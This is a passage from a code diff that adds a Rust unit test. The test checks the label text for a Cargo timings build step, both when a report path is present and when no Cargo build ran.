+            Some("note: tail line 13")
+        );
+    }
+
+    #[test]
+    fn timings_step_labels_report_path_or_no_cargo() {
+        let report = PathBuf::from("/tmp/target/cargo-timings/cargo-timing.html");
+        assert_eq!(
+            Step::Timings(Some(report.clone())).label(),
+            format!("Cargo timings: {}", report.display())
+        );
+        assert_eq!(
+            Step::Timings(None).label(),
+            "Cargo timings: no Cargo build ran."
+        );
     }
 }
 
